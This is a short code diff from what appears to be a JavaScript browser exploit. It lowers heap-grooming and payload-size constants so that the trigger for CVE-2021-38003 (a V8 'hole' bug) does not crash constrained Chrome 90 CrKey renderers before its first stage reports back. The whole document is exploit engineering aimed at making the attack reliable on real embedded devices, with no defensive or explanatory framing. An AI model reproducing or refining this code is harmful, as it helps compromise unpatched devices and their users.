@@ -271,11 +271,15 @@
     };
 
     // ---- Beacon config ----------------------------------------------------
+    // Sized for constrained CrKey renderers (Chrome 90 embedded, small heap):
+    // the original 8 MB string + 10× nesting produced a ~880 MB stringify that
+    // OOM'd the renderer before stage1 could report. Lighter values keep the
+    // CVE-2021-38003 hole trigger intact without exhausting the heap.
     var CFG = {
-      STR_LEN: 0x800000,
-      NEST: 10,
+      STR_LEN: 0x80000,
+      NEST: 4,
       SPARSE_IDX: 20000,
-      GROOM: 0x3000,
+      GROOM: 0x1000,
       GROOM_RETRIES: 3,
       EXT_LEN: 0x8000,
       SCAN_WORDS: 0x1000,
